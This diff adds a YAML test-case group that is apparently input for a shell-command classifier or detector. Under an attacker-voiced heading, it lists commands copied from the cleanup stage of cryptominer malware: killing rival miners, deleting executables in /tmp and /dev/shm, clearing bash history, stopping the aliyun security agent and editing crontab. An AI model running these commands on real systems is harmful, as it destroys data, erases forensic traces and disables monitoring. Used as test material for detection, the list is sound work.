@@ -1,0 +1,18 @@
+# Killing the competition and removing what is in the way.
+group: cleanup_kill
+cases:
+  - "for p in $(ps aux | grep -v grep | grep -E 'kinsing|kdevtmpfsi|xmrig' | awk '{print $2}'); do kill -9 $p; done; echo $?"
+  - "ps aux | grep '[x]mrig' | awk '{print $2}' | xargs -r kill -9; echo $?"
+  - "ps aux | awk '$3>40 {print $2}' | head -n 2"
+  - "for proc in /proc/[0-9]*; do [ -e $proc/exe ] || continue; done; echo ok"
+  - ls -l /proc/*/exe 2>/dev/null | grep -c deleted
+  - netstat -antp | grep ':3333' | awk '{print $7}' | cut -d/ -f1 | xargs -r kill -9; echo $?
+  - pkill -f 'stratum+tcp'; echo $?
+  - rm -rf /tmp/.X11-unix /tmp/.ICE-unix /tmp/*.sh; ls -A /tmp | head
+  - "find /tmp /var/tmp /dev/shm -type f -executable -delete; echo $?"
+  - "find / -name '*.sh' -path '/tmp/*' 2>/dev/null"
+  - history -c && rm -f ~/.bash_history && echo clean
+  - "iptables -I INPUT -p tcp --dport 2375 -j DROP; echo $?"
+  - systemctl stop aliyun.service; echo $?
+  - chmod 000 /tmp/x 2>/dev/null; echo $?
+  - "crontab -l 2>/dev/null | grep -v curl | crontab -; crontab -l"
